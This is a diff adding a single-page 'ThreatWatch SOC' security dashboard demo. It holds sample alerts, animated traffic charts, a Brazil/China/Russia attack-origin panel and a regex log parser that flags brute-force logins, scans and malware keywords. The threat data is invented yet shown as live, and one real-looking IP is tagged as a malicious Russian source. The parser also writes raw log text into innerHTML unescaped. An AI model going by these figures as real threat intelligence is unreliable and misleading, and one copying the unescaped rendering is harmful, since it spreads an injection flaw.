@@ -1,0 +1,603 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>ThreatWatch SOC — Bade's Security Dashboard</title>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg:#050a0f; --surface:#0a1520; --border:#0d2a3a;
+    --accent:#00d4ff; --green:#00ff88; --red:#ff3355;
+    --yellow:#ffcc00; --orange:#ff7700; --text:#c8e0ec; --muted:#4a7a8a;
+    --font-mono:'Share Tech Mono',monospace; --font-ui:'Rajdhani',sans-serif;
+  }
+  *{margin:0;padding:0;box-sizing:border-box;}
+  body{background:var(--bg);color:var(--text);font-family:var(--font-ui);font-size:14px;min-height:100vh;overflow-x:hidden;}
+  body::after{content:'';position:fixed;inset:0;background:repeating-linear-gradient(0deg,transparent,transparent 2px,rgba(0,0,0,0.07) 2px,rgba(0,0,0,0.07) 4px);pointer-events:none;z-index:9999;}
+
+  /* HEADER */
+  header{display:flex;align-items:center;justify-content:space-between;padding:12px 24px;background:var(--surface);border-bottom:1px solid var(--border);position:sticky;top:0;z-index:200;flex-wrap:wrap;gap:8px;}
+  .logo{font-family:var(--font-mono);font-size:18px;color:var(--accent);letter-spacing:3px;text-transform:uppercase;}
+  .logo span{color:var(--green);}
+  .header-meta{display:flex;gap:16px;align-items:center;font-family:var(--font-mono);font-size:11px;color:var(--muted);flex-wrap:wrap;}
+  .live-dot{display:inline-block;width:8px;height:8px;border-radius:50%;background:var(--green);box-shadow:0 0 8px var(--green);animation:pulse 1.4s ease-in-out infinite;margin-right:6px;}
+  @keyframes pulse{0%,100%{opacity:1;transform:scale(1)}50%{opacity:.4;transform:scale(1.3)}}
+  .threat-level{padding:3px 10px;border-radius:2px;font-size:11px;font-weight:700;letter-spacing:2px;background:rgba(255,51,85,0.15);border:1px solid var(--red);color:var(--red);text-transform:uppercase;}
+
+  /* FEATURE BAR */
+  .feature-bar{display:flex;align-items:center;gap:10px;padding:8px 20px;background:rgba(8,18,28,0.98);border-bottom:1px solid var(--border);flex-wrap:wrap;}
+  .feature-bar label.bar-label{font-family:var(--font-mono);font-size:10px;color:var(--muted);letter-spacing:2px;text-transform:uppercase;white-space:nowrap;}
+  .upload-zone{display:flex;align-items:center;gap:8px;padding:5px 12px;border:1px dashed var(--border);border-radius:3px;cursor:pointer;transition:border-color .2s,background .2s;}
+  .upload-zone:hover{border-color:var(--accent);background:rgba(0,212,255,0.05);}
+  .upload-zone input{display:none;}
+  .upload-zone span{font-family:var(--font-mono);font-size:10px;color:var(--muted);}
+  #upload-status{font-family:var(--font-mono);font-size:10px;color:var(--green);}
+  .divider{width:1px;height:20px;background:var(--border);margin:0 4px;}
+  .filter-group{display:flex;gap:4px;}
+  .filter-btn{padding:4px 12px;border-radius:2px;border:1px solid var(--border);background:transparent;color:var(--muted);font-family:var(--font-mono);font-size:10px;letter-spacing:1px;cursor:pointer;text-transform:uppercase;transition:all .15s;}
+  .filter-btn:hover{border-color:var(--accent);color:var(--accent);}
+  .filter-btn.active{color:var(--bg);font-weight:700;}
+  .filter-btn[data-f="all"].active    {background:var(--accent);border-color:var(--accent);}
+  .filter-btn[data-f="critical"].active{background:var(--red);border-color:var(--red);}
+  .filter-btn[data-f="high"].active   {background:var(--orange);border-color:var(--orange);}
+  .filter-btn[data-f="medium"].active {background:var(--yellow);border-color:var(--yellow);}
+  .filter-btn[data-f="low"].active    {background:var(--green);border-color:var(--green);}
+  .search-wrap{position:relative;}
+  .search-wrap input{background:rgba(0,0,0,.3);border:1px solid var(--border);color:var(--text);font-family:var(--font-mono);font-size:11px;padding:5px 10px 5px 28px;border-radius:2px;width:180px;outline:none;transition:border-color .2s;}
+  .search-wrap input:focus{border-color:var(--accent);}
+  .search-wrap::before{content:'⌕';position:absolute;left:8px;top:50%;transform:translateY(-50%);color:var(--muted);font-size:14px;pointer-events:none;}
+
+  /* GRID */
+  .grid{display:grid;grid-template-columns:280px 1fr 300px;grid-template-rows:auto 1fr auto;gap:1px;background:var(--border);min-height:calc(100vh - 95px);}
+
+  /* PANEL */
+  .panel{background:var(--surface);padding:16px;overflow:hidden;}
+  .panel-title{font-family:var(--font-mono);font-size:10px;letter-spacing:3px;color:var(--muted);text-transform:uppercase;margin-bottom:14px;padding-bottom:8px;border-bottom:1px solid var(--border);display:flex;justify-content:space-between;align-items:center;}
+  .badge{background:var(--accent);color:var(--bg);font-size:9px;padding:1px 6px;border-radius:2px;font-weight:700;}
+  .badge.red{background:var(--red);}
+  .badge.green{background:var(--green);color:var(--bg);}
+
+  /* STAT CARDS */
+  .stats-row{grid-column:1/-1;display:grid;grid-template-columns:repeat(5,1fr);gap:1px;background:var(--border);}
+  .stat-card{background:var(--surface);padding:16px 20px;position:relative;overflow:hidden;}
+  .stat-card::before{content:'';position:absolute;top:0;left:0;right:0;height:2px;}
+  .stat-card.critical::before{background:var(--red);}
+  .stat-card.high::before{background:var(--orange);}
+  .stat-card.medium::before{background:var(--yellow);}
+  .stat-card.low::before{background:var(--green);}
+  .stat-card.info::before{background:var(--accent);}
+  .stat-label{font-family:var(--font-mono);font-size:9px;letter-spacing:2px;color:var(--muted);text-transform:uppercase;margin-bottom:6px;}
+  .stat-value{font-family:var(--font-mono);font-size:32px;font-weight:400;line-height:1;}
+  .stat-card.critical .stat-value{color:var(--red);}
+  .stat-card.high .stat-value{color:var(--orange);}
+  .stat-card.medium .stat-value{color:var(--yellow);}
+  .stat-card.low .stat-value{color:var(--green);}
+  .stat-card.info .stat-value{color:var(--accent);}
+  .stat-delta{font-size:11px;color:var(--muted);margin-top:4px;}
+  .stat-delta.up{color:var(--red);}
+  .stat-delta.down{color:var(--green);}
+
+  /* ALERT FEED */
+  .alert-list{display:flex;flex-direction:column;gap:6px;max-height:460px;overflow-y:auto;}
+  .alert-list::-webkit-scrollbar{width:3px;}
+  .alert-list::-webkit-scrollbar-thumb{background:var(--border);}
+  .alert-item{padding:8px 10px;border-left:3px solid transparent;background:rgba(255,255,255,0.02);border-radius:0 2px 2px 0;cursor:pointer;transition:background .15s;animation:slideIn .25s ease-out both;}
+  .alert-item:hover{background:rgba(0,212,255,0.06);}
+  @keyframes slideIn{from{opacity:0;transform:translateX(-8px)}to{opacity:1;transform:translateX(0)}}
+  .alert-item.critical{border-color:var(--red);}
+  .alert-item.high{border-color:var(--orange);}
+  .alert-item.medium{border-color:var(--yellow);}
+  .alert-item.low{border-color:var(--green);}
+  .alert-header{display:flex;justify-content:space-between;align-items:center;margin-bottom:3px;}
+  .alert-sev{font-size:9px;font-weight:700;letter-spacing:1px;text-transform:uppercase;padding:1px 5px;border-radius:2px;}
+  .alert-item.critical .alert-sev{background:rgba(255,51,85,.2);color:var(--red);}
+  .alert-item.high .alert-sev{background:rgba(255,119,0,.2);color:var(--orange);}
+  .alert-item.medium .alert-sev{background:rgba(255,204,0,.2);color:var(--yellow);}
+  .alert-item.low .alert-sev{background:rgba(0,255,136,.2);color:var(--green);}
+  .alert-time{font-family:var(--font-mono);font-size:10px;color:var(--muted);}
+  .alert-msg{font-size:12px;color:var(--text);font-weight:500;}
+  .alert-src{font-family:var(--font-mono);font-size:10px;color:var(--muted);margin-top:2px;}
+  .no-results{font-family:var(--font-mono);font-size:11px;color:var(--muted);text-align:center;padding:24px;display:none;}
+  .parse-banner{font-family:var(--font-mono);font-size:11px;padding:7px 10px;background:rgba(0,255,136,0.08);border:1px solid rgba(0,255,136,0.2);border-radius:2px;color:var(--green);margin-bottom:10px;display:none;}
+
+  /* CENTER */
+  .sparkline-row{display:flex;align-items:center;gap:8px;margin-bottom:10px;}
+  .sparkline-label{font-size:11px;color:var(--muted);width:120px;flex-shrink:0;}
+  canvas.spark{flex:1;height:28px;}
+  .sparkline-val{font-family:var(--font-mono);font-size:12px;color:var(--accent);width:50px;text-align:right;}
+  .origin-row{display:flex;align-items:center;gap:10px;padding:5px 0;border-bottom:1px solid var(--border);font-size:12px;}
+  .origin-flag{font-size:16px;}
+  .origin-country{flex:1;font-weight:600;}
+  .origin-bar-wrap{width:80px;height:4px;background:var(--border);border-radius:2px;overflow:hidden;}
+  .origin-bar{height:100%;border-radius:2px;background:var(--red);transition:width 1.2s ease;}
+  .origin-count{font-family:var(--font-mono);font-size:11px;color:var(--muted);width:30px;text-align:right;}
+  .prog-row{margin-bottom:10px;}
+  .prog-label{display:flex;justify-content:space-between;font-size:12px;margin-bottom:4px;}
+  .prog-bar-track{height:5px;background:var(--border);border-radius:3px;overflow:hidden;}
+  .prog-bar-fill{height:100%;border-radius:3px;transition:width 1.2s ease;}
+  .log-wrap{font-family:var(--font-mono);font-size:11px;max-height:180px;overflow-y:auto;}
+  .log-wrap::-webkit-scrollbar{width:3px;}
+  .log-wrap::-webkit-scrollbar-thumb{background:var(--border);}
+  .log-line{padding:2px 0;border-bottom:1px solid rgba(13,42,58,.5);animation:fadeIn .3s ease;}
+  .log-line .ts{color:var(--muted);margin-right:8px;}
+  .log-line .ok{color:var(--green);}
+  .log-line .err{color:var(--red);}
+  .log-line .warn{color:var(--yellow);}
+  @keyframes fadeIn{from{opacity:0}to{opacity:1}}
+
+  /* RIGHT */
+  .ip-block{font-family:var(--font-mono);font-size:11px;background:rgba(0,0,0,.3);border:1px solid var(--border);padding:10px;border-radius:2px;margin-top:10px;}
+  .ip-row{display:flex;justify-content:space-between;padding:2px 0;}
+  .ip-key{color:var(--muted);}
+  .ip-val{color:var(--accent);}
+  .ip-val.red{color:var(--red);}
+
+  /* GITHUB FOOTER */
+  .gh-footer{grid-column:1/-1;background:rgba(0,212,255,0.04);border-top:1px solid var(--border);padding:10px 24px;display:flex;align-items:center;gap:16px;font-family:var(--font-mono);font-size:10px;color:var(--muted);flex-wrap:wrap;}
+  .gh-footer strong{color:var(--accent);}
+  .gh-footer code{background:rgba(0,0,0,.4);padding:2px 6px;border-radius:2px;color:var(--green);font-size:10px;}
+  .gh-footer a{color:var(--accent);text-decoration:none;}
+  .gh-footer a:hover{text-decoration:underline;}
+
+  /* MODAL */
+  .modal-bg{position:fixed;inset:0;background:rgba(0,0,0,.75);z-index:500;display:none;align-items:center;justify-content:center;}
+  .modal-bg.open{display:flex;}
+  .modal{background:var(--surface);border:1px solid var(--border);border-top:2px solid var(--accent);border-radius:4px;padding:20px;width:440px;max-width:92vw;}
+  .modal h3{font-family:var(--font-mono);color:var(--accent);font-size:12px;letter-spacing:2px;margin-bottom:14px;text-transform:uppercase;}
+  .modal-detail{font-family:var(--font-mono);font-size:11px;background:rgba(0,0,0,.4);border:1px solid var(--border);padding:10px;border-radius:2px;}
+  .modal-detail .mrow{display:flex;justify-content:space-between;padding:3px 0;border-bottom:1px solid rgba(13,42,58,.5);}
+  .modal-detail .mrow:last-child{border:none;}
+  .modal-detail .mk{color:var(--muted);}
+  .modal-detail .mv{color:var(--accent);}
+  .modal-detail .mv.red{color:var(--red);}
+  .modal-detail .mv.orange{color:var(--orange);}
+  .modal-detail .mv.yellow{color:var(--yellow);}
+  .modal-actions{display:flex;gap:8px;margin-top:12px;}
+  .modal-btn{flex:1;padding:6px;border-radius:2px;border:1px solid var(--border);background:transparent;color:var(--muted);font-family:var(--font-mono);font-size:10px;cursor:pointer;text-transform:uppercase;transition:all .15s;}
+  .modal-btn:hover{border-color:var(--accent);color:var(--accent);}
+  .modal-btn.danger{border-color:var(--red);color:var(--red);}
+  .modal-btn.danger:hover{background:rgba(255,51,85,.15);}
+  .modal-close{float:right;background:transparent;border:1px solid var(--border);color:var(--muted);padding:3px 8px;border-radius:2px;cursor:pointer;font-family:var(--font-mono);font-size:10px;margin-bottom:10px;}
+  .modal-close:hover{border-color:var(--red);color:var(--red);}
+</style>
+</head>
+<body>
+
+<header>
+  <div class="logo">Threat<span>Watch</span> SOC</div>
+  <div class="header-meta">
+    <span><span class="live-dot"></span>LIVE MONITORING</span>
+    <span id="clock">--:--:--</span>
+    <span>ANALYST: <strong style="color:var(--accent)">BADE</strong></span>
+    <span class="threat-level">THREAT LVL: HIGH</span>
+  </div>
+</header>
+
+<!-- FEATURE BAR: Upload + Filter + Search -->
+<div class="feature-bar">
+  <label class="bar-label">Log File:</label>
+  <label class="upload-zone" id="upload-zone">
+    <span>📂</span>
+    <span id="upload-label">Upload .log file</span>
+    <input type="file" id="log-file-input" accept=".log,.txt">
+  </label>
+  <span id="upload-status"></span>
+  <div class="divider"></div>
+  <label class="bar-label">Filter:</label>
+  <div class="filter-group">
+    <button class="filter-btn active" data-f="all">All</button>
+    <button class="filter-btn" data-f="critical">Critical</button>
+    <button class="filter-btn" data-f="high">High</button>
+    <button class="filter-btn" data-f="medium">Medium</button>
+    <button class="filter-btn" data-f="low">Low</button>
+  </div>
+  <div class="search-wrap" style="margin-left:8px">
+    <input type="text" id="search-input" placeholder="Search alerts...">
+  </div>
+</div>
+
+<div class="grid">
+
+  <!-- STAT CARDS -->
+  <div class="stats-row">
+    <div class="stat-card critical"><div class="stat-label">Critical Alerts</div><div class="stat-value" id="s-crit">0</div><div class="stat-delta up">↑ +3 last hour</div></div>
+    <div class="stat-card high">   <div class="stat-label">High Severity</div> <div class="stat-value" id="s-high">0</div><div class="stat-delta up">↑ +12 last hour</div></div>
+    <div class="stat-card medium"> <div class="stat-label">Medium Severity</div><div class="stat-value" id="s-med">0</div><div class="stat-delta down">↓ -5 last hour</div></div>
+    <div class="stat-card low">    <div class="stat-label">Blocked Threats</div><div class="stat-value" id="s-blocked">0</div><div class="stat-delta">↑ +47 today</div></div>
+    <div class="stat-card info">   <div class="stat-label">Monitored Hosts</div><div class="stat-value" id="s-hosts">0</div><div class="stat-delta">all systems nominal</div></div>
+  </div>
+
+  <!-- LEFT: ALERT FEED -->
+  <div class="panel" style="grid-row:2">
+    <div class="panel-title">Live Alert Feed <span class="badge red" id="alert-count">0</span></div>
+    <div class="parse-banner" id="parse-banner"></div>
+    <div class="alert-list" id="alert-feed"></div>
+    <div class="no-results" id="no-results">No alerts match this filter</div>
+  </div>
+
+  <!-- CENTER -->
+  <div style="display:flex;flex-direction:column;gap:1px;background:var(--border);">
+    <div class="panel">
+      <div class="panel-title">Traffic Analysis <span class="badge">LIVE</span></div>
+      <div id="sparklines"></div>
+    </div>
+    <div class="panel" style="flex:1">
+      <div class="panel-title">Attack Origins <span class="badge red">GLOBAL</span></div>
+      <div id="origins"></div>
+      <div style="margin-top:18px">
+        <div class="panel-title" style="margin-bottom:10px">Threat Categories</div>
+        <div id="threat-cats"></div>
+      </div>
+    </div>
+    <div class="panel">
+      <div class="panel-title">Raw Event Log <span class="badge green">SIEM</span></div>
+      <div class="log-wrap" id="event-log"></div>
+    </div>
+  </div>
+
+  <!-- RIGHT -->
+  <div style="display:flex;flex-direction:column;gap:1px;background:var(--border);">
+    <div class="panel">
+      <div class="panel-title">Network Topology</div>
+      <canvas id="net" height="200"></canvas>
+    </div>
+    <div class="panel">
+      <div class="panel-title">Top Offender IP</div>
+      <div class="ip-block">
+        <div class="ip-row"><span class="ip-key">IP Address</span><span class="ip-val red">45.33.32.156</span></div>
+        <div class="ip-row"><span class="ip-key">Country</span>   <span class="ip-val">🇷🇺 Russia</span></div>
+        <div class="ip-row"><span class="ip-key">ASN</span>       <span class="ip-val">AS63949</span></div>
+        <div class="ip-row"><span class="ip-key">Hits (24h)</span><span class="ip-val red">1,247</span></div>
+        <div class="ip-row"><span class="ip-key">Type</span>      <span class="ip-val red">Brute Force</span></div>
+        <div class="ip-row"><span class="ip-key">Status</span>    <span class="ip-val red">BLOCKED</span></div>
+        <div class="ip-row"><span class="ip-key">First Seen</span><span class="ip-val">2024-12-08</span></div>
+        <div class="ip-row"><span class="ip-key">Reputation</span><span class="ip-val red">MALICIOUS</span></div>
+      </div>
+    </div>
+    <div class="panel">
+      <div class="panel-title">System Health</div>
+      <div id="health-bars"></div>
+    </div>
+  </div>
+
+  <!-- GITHUB FOOTER -->
+  <div class="gh-footer">
+    <span>🐙 <strong>GitHub Pages Ready</strong></span>
+    <span>1. Create new repo &nbsp;→&nbsp; 2. Upload this file as <code>index.html</code> &nbsp;→&nbsp; 3. Settings → Pages → Deploy from <code>main</code></span>
+    <span>Your live link: <a href="#">https://yourusername.github.io/soc-dashboard</a></span>
+  </div>
+
+</div>
+
+<!-- ALERT DETAIL MODAL -->
+<div class="modal-bg" id="modal">
+  <div class="modal">
+    <button class="modal-close" id="modal-close">✕ CLOSE</button>
+    <h3 id="modal-title">Alert Detail</h3>
+    <div class="modal-detail" id="modal-body"></div>
+    <div class="modal-actions">
+      <button class="modal-btn" onclick="closeModal()">Mark Investigated</button>
+      <button class="modal-btn" onclick="closeModal()">Escalate</button>
+      <button class="modal-btn danger" onclick="closeModal()">Block IP</button>
+    </div>
+  </div>
+</div>
+
+<script>
+// CLOCK
+function updateClock(){document.getElementById('clock').textContent=new Date().toLocaleTimeString('en-US',{hour12:false});}
+setInterval(updateClock,1000);updateClock();
+
+// COUNTER ANIMATION
+function animateCount(el,target,duration=1400){
+  let start=0,step=target/(duration/16);
+  let t=setInterval(()=>{start=Math.min(start+step,target);el.textContent=Math.round(start).toLocaleString();if(start>=target)clearInterval(t);},16);
+}
+setTimeout(()=>{
+  animateCount(document.getElementById('s-crit'),7);
+  animateCount(document.getElementById('s-high'),23);
+  animateCount(document.getElementById('s-med'),41);
+  animateCount(document.getElementById('s-blocked'),312);
+  animateCount(document.getElementById('s-hosts'),84);
+},200);
+
+// ALERT STATE
+let allAlerts=[];
+let currentFilter='all';
+let currentSearch='';
+
+const defaultAlerts=[
+  {sev:'critical',msg:'Ransomware signature detected',         src:'10.0.1.45 → FILESERVER-01',   time:'14:32:07',ip:'10.0.1.45',    type:'Malware',       action:'Quarantine host immediately'},
+  {sev:'critical',msg:'Admin brute force — 50+ attempts',      src:'45.33.32.156 → DC-01',        time:'14:31:54',ip:'45.33.32.156', type:'Brute Force',   action:'Block IP at firewall'},
+  {sev:'high',    msg:'Lateral movement detected via SMB',      src:'10.0.1.22 → 10.0.1.103',     time:'14:31:40',ip:'10.0.1.22',    type:'Lateral Move',  action:'Isolate both hosts'},
+  {sev:'high',    msg:'Suspicious PowerShell execution',        src:'WORKSTATION-07',              time:'14:30:22',ip:'10.0.1.33',    type:'Execution',     action:'Kill process, image memory'},
+  {sev:'high',    msg:'Data exfil — 2.3GB outbound transfer',   src:'10.0.1.78 → 185.220.101.34', time:'14:29:11',ip:'10.0.1.78',    type:'Exfiltration',  action:'Block connection, alert mgr'},
+  {sev:'medium',  msg:'Port scan from external IP',             src:'91.108.4.102 → DMZ',          time:'14:28:55',ip:'91.108.4.102', type:'Recon',         action:'Monitor & log'},
+  {sev:'medium',  msg:'Failed MFA — 3 consecutive attempts',    src:'user: jsmith',                time:'14:27:33',ip:'10.0.1.55',    type:'Auth Failure',  action:'Lock account temporarily'},
+  {sev:'medium',  msg:'Unpatched CVE-2024-1234 detected',       src:'WEBSERVER-02',                time:'14:26:10',ip:'10.0.1.12',    type:'Vulnerability', action:'Patch immediately'},
+  {sev:'low',     msg:'USB device inserted on endpoint',        src:'WORKSTATION-12',              time:'14:25:01',ip:'10.0.1.66',    type:'Policy',        action:'Log and monitor'},
+  {sev:'low',     msg:'Off-hours login detected',               src:'user: bthompson',             time:'14:24:45',ip:'10.0.1.71',    type:'Anomaly',       action:'Verify with user manager'},
+  {sev:'low',     msg:'DNS query to known bad domain',          src:'10.0.1.55',                   time:'14:23:30',ip:'10.0.1.55',    type:'DNS Threat',    action:'Block domain in DNS filter'},
+];
+allAlerts=[...defaultAlerts];
+
+// RENDER ALERTS
+const feed=document.getElementById('alert-feed');
+const noResults=document.getElementById('no-results');
+
+function renderAlerts(){
+  feed.innerHTML='';
+  let visible=0;
+  allAlerts.forEach((a,idx)=>{
+    const matchF=currentFilter==='all'||a.sev===currentFilter;
+    const matchS=currentSearch===''||
+      a.msg.toLowerCase().includes(currentSearch)||
+      a.src.toLowerCase().includes(currentSearch)||
+      a.sev.toLowerCase().includes(currentSearch)||
+      (a.type||'').toLowerCase().includes(currentSearch);
+    if(!matchF||!matchS)return;
+    visible++;
+    const div=document.createElement('div');
+    div.className=`alert-item ${a.sev}`;
+    div.style.animationDelay=`${visible*35}ms`;
+    div.innerHTML=`
+      <div class="alert-header">
+        <span class="alert-sev">${a.sev}</span>
+        <span class="alert-time">${a.time}</span>
+      </div>
+      <div class="alert-msg">${a.msg}</div>
+      <div class="alert-src">${a.src}</div>`;
+    div.addEventListener('click',()=>openModal(a));
+    feed.appendChild(div);
+  });
+  document.getElementById('alert-count').textContent=allAlerts.length;
+  noResults.style.display=visible===0?'block':'none';
+}
+renderAlerts();
+
+// LIVE ALERTS every 8s
+const livePool=[
+  {sev:'critical',msg:'New C2 beacon detected',        src:'10.0.1.91 → 185.220.101.45',ip:'10.0.1.91', type:'C2 Comms',    action:'Isolate host and investigate'},
+  {sev:'high',    msg:'Privilege escalation attempt',  src:'user: guest → ADMIN',        ip:'10.0.1.44', type:'Priv Esc',    action:'Terminate session immediately'},
+  {sev:'medium',  msg:'Anomalous login time detected', src:'user: mjones',               ip:'10.0.1.88', type:'Anomaly',     action:'Alert user manager'},
+];
+let liveIdx=0;
+setInterval(()=>{
+  const a={...livePool[liveIdx%livePool.length],time:new Date().toLocaleTimeString('en-US',{hour12:false})};
+  liveIdx++;
+  allAlerts.unshift(a);
+  renderAlerts();
+},8000);
+
+// FILTER BUTTONS
+document.querySelectorAll('.filter-btn').forEach(btn=>{
+  btn.addEventListener('click',()=>{
+    document.querySelectorAll('.filter-btn').forEach(b=>b.classList.remove('active'));
+    btn.classList.add('active');
+    currentFilter=btn.dataset.f;
+    renderAlerts();
+  });
+});
+
+// SEARCH
+document.getElementById('search-input').addEventListener('input',e=>{
+  currentSearch=e.target.value.toLowerCase().trim();
+  renderAlerts();
+});
+
+// MODAL
+function sevColor(s){return s==='critical'?'red':s==='high'?'orange':s==='medium'?'yellow':'';}
+function openModal(a){
+  document.getElementById('modal-title').textContent=`${(a.type||'Alert').toUpperCase()} — ${a.sev.toUpperCase()} SEVERITY`;
+  document.getElementById('modal-body').innerHTML=`
+    <div class="mrow"><span class="mk">Severity</span>   <span class="mv ${sevColor(a.sev)}">${a.sev.toUpperCase()}</span></div>
+    <div class="mrow"><span class="mk">Time</span>       <span class="mv">${a.time}</span></div>
+    <div class="mrow"><span class="mk">Alert</span>      <span class="mv">${a.msg}</span></div>
+    <div class="mrow"><span class="mk">Source</span>     <span class="mv">${a.src}</span></div>
+    <div class="mrow"><span class="mk">IP</span>         <span class="mv red">${a.ip||'N/A'}</span></div>
+    <div class="mrow"><span class="mk">Type</span>       <span class="mv">${a.type||'Unknown'}</span></div>
+    <div class="mrow"><span class="mk">Action</span>     <span class="mv">${a.action||'Investigate'}</span></div>
+    <div class="mrow"><span class="mk">Status</span>     <span class="mv yellow">OPEN — Awaiting triage</span></div>`;
+  document.getElementById('modal').classList.add('open');
+}
+function closeModal(){document.getElementById('modal').classList.remove('open');}
+document.getElementById('modal-close').addEventListener('click',closeModal);
+document.getElementById('modal').addEventListener('click',e=>{if(e.target===document.getElementById('modal'))closeModal();});
+
+// LOG FILE PARSER (connects to your Python log_analyzer.py output format)
+document.getElementById('log-file-input').addEventListener('change',function(){
+  const file=this.files[0];
+  if(!file)return;
+  document.getElementById('upload-label').textContent=file.name;
+  const reader=new FileReader();
+  reader.onload=function(e){
+    const lines=e.target.result.split('\n');
+    const parsed=parseLogFile(lines);
+    if(parsed.length>0){
+      allAlerts=[...parsed,...defaultAlerts];
+      renderAlerts();
+      const banner=document.getElementById('parse-banner');
+      banner.textContent=`✓ Parsed "${file.name}" — found ${parsed.length} threat event(s) from your log file`;
+      banner.style.display='block';
+      document.getElementById('upload-status').textContent=`✓ ${parsed.length} threats found`;
+    } else {
+      document.getElementById('upload-status').textContent='⚠ No threats detected in log';
+    }
+  };
+  reader.readAsText(file);
+});
+
+function parseLogFile(lines){
+  const results=[];
+  const failedLogins={};
+  const THRESHOLD=5;
+  lines.forEach(line=>{
+    // Brute force: failed passwords
+    const failMatch=line.match(/(\d+\.\d+\.\d+\.\d+).*Failed password/);
+    if(failMatch){
+      const ip=failMatch[1];
+      failedLogins[ip]=(failedLogins[ip]||0)+1;
+      if(failedLogins[ip]===THRESHOLD){
+        results.push({sev:'high',msg:`Brute force — ${THRESHOLD}+ failed SSH logins`,src:`${ip} → SSH`,time:extractTime(line)||ts(),ip,type:'Brute Force',action:'Block IP at firewall'});
+      }
+    }
+    // Critical: login success after brute force
+    const successMatch=line.match(/(\d+\.\d+\.\d+\.\d+).*Accepted password/);
+    if(successMatch){
+      const ip=successMatch[1];
+      if(failedLogins[ip]>=THRESHOLD){
+        results.push({sev:'critical',msg:`Login SUCCESS after ${failedLogins[ip]} failed attempts — possible compromise`,src:`${ip} → SSH`,time:extractTime(line)||ts(),ip,type:'Account Compromise',action:'Isolate and investigate immediately'});
+      }
+    }
+    // Port scan
+    if(/nmap|port.?scan|masscan/i.test(line)){
+      const m=line.match(/(\d+\.\d+\.\d+\.\d+)/);
+      results.push({sev:'medium',msg:'Port scanning activity detected',src:m?m[1]:'Unknown source',time:extractTime(line)||ts(),ip:m?m[1]:'?',type:'Recon',action:'Monitor and consider block'});
+    }
+    // Malware
+    if(/trojan|malware|ransomware|virus|exploit/i.test(line)){
+      results.push({sev:'critical',msg:'Malware signature detected in log',src:line.substring(0,55)+'...',time:extractTime(line)||ts(),ip:'N/A',type:'Malware',action:'Quarantine affected system'});
+    }
+    // Privilege escalation
+    if(/sudo.*FAILED|sudo.*incorrect/i.test(line)){
+      const m=line.match(/(\d+\.\d+\.\d+\.\d+)/);
+      results.push({sev:'medium',msg:'Failed sudo attempt — possible privilege escalation',src:line.substring(0,50),time:extractTime(line)||ts(),ip:m?m[1]:'local',type:'Priv Esc',action:'Review user permissions'});
+    }
+  });
+  return results;
+}
+function extractTime(line){const m=line.match(/\d{2}:\d{2}:\d{2}/);return m?m[0]:null;}
+function ts(){return new Date().toLocaleTimeString('en-US',{hour12:false});}
+
+// SPARKLINES
+const sparkData=[
+  {label:'Inbound Traffic', color:'#00d4ff',val:'4.2 Gb/s'},
+  {label:'Outbound Traffic',color:'#00ff88',val:'1.8 Gb/s'},
+  {label:'Blocked Packets', color:'#ff3355',val:'12.4k/s'},
+  {label:'DNS Queries',     color:'#ffcc00',val:'847/s'},
+];
+const sparkContainer=document.getElementById('sparklines');
+sparkData.forEach(s=>{
+  const row=document.createElement('div');row.className='sparkline-row';
+  const lbl=document.createElement('div');lbl.className='sparkline-label';lbl.textContent=s.label;
+  const cv=document.createElement('canvas');cv.className='spark';cv.height=28;
+  const val=document.createElement('div');val.className='sparkline-val';val.textContent=s.val;
+  row.append(lbl,cv,val);sparkContainer.appendChild(row);
+  const ctx=cv.getContext('2d');
+  const pts=Array.from({length:30},()=>Math.random()*0.7+0.15);
+  function drawSpark(){
+    const W=cv.offsetWidth*devicePixelRatio||200,H=28*devicePixelRatio;
+    cv.width=W;cv.height=H;ctx.clearRect(0,0,W,H);
+    const step=W/(pts.length-1);
+    ctx.beginPath();
+    pts.forEach((p,i)=>{const x=i*step,y=H-(p*H);i===0?ctx.moveTo(x,y):ctx.lineTo(x,y);});
+    const grad=ctx.createLinearGradient(0,0,0,H);
+    grad.addColorStop(0,s.color+'44');grad.addColorStop(1,'transparent');
+    ctx.strokeStyle=s.color;ctx.lineWidth=1.5*devicePixelRatio;ctx.stroke();
+    ctx.lineTo(W,H);ctx.lineTo(0,H);ctx.fillStyle=grad;ctx.fill();
+  }
+  drawSpark();
+  setInterval(()=>{pts.shift();pts.push(Math.random()*0.7+0.15);drawSpark();},900+Math.random()*600);
+});
+
+// ORIGINS
+const origins=[
+  {flag:'🇷🇺',country:'Russia', pct:72,count:412},
+  {flag:'🇨🇳',country:'China',  pct:55,count:318},
+  {flag:'🇧🇷',country:'Brazil', pct:30,count:174},
+  {flag:'🇩🇪',country:'Germany',pct:18,count:103},
+  {flag:'🇺🇸',country:'USA',    pct:12,count:69},
+];
+const origEl=document.getElementById('origins');
+origins.forEach(o=>{origEl.innerHTML+=`<div class="origin-row"><span class="origin-flag">${o.flag}</span><span class="origin-country">${o.country}</span><div class="origin-bar-wrap"><div class="origin-bar" style="width:0%" data-w="${o.pct}%"></div></div><span class="origin-count">${o.count}</span></div>`;});
+setTimeout(()=>document.querySelectorAll('.origin-bar').forEach(b=>b.style.width=b.dataset.w),500);
+
+// THREAT CATS
+const cats=[
+  {label:'Brute Force',       pct:78,color:'#ff3355'},
+  {label:'Malware/Ransomware',pct:55,color:'#ff7700'},
+  {label:'Phishing',          pct:42,color:'#ffcc00'},
+  {label:'Port Scanning',     pct:30,color:'#00d4ff'},
+  {label:'Data Exfiltration', pct:18,color:'#00ff88'},
+];
+const catEl=document.getElementById('threat-cats');
+cats.forEach(c=>{catEl.innerHTML+=`<div class="prog-row"><div class="prog-label"><span>${c.label}</span><span style="color:${c.color};font-family:var(--font-mono)">${c.pct}%</span></div><div class="prog-bar-track"><div class="prog-bar-fill" style="width:0%;background:${c.color}" data-w="${c.pct}%"></div></div></div>`;});
+setTimeout(()=>document.querySelectorAll('.prog-bar-fill').forEach(b=>b.style.width=b.dataset.w),600);
+
+// HEALTH
+const health=[
+  {label:'Firewall',      pct:98,color:'#00ff88'},
+  {label:'IDS/IPS',       pct:94,color:'#00ff88'},
+  {label:'SIEM Ingestion',pct:87,color:'#ffcc00'},
+  {label:'Endpoint EDR',  pct:76,color:'#ffcc00'},
+  {label:'Threat Intel',  pct:61,color:'#ff7700'},
+];
+const healthEl=document.getElementById('health-bars');
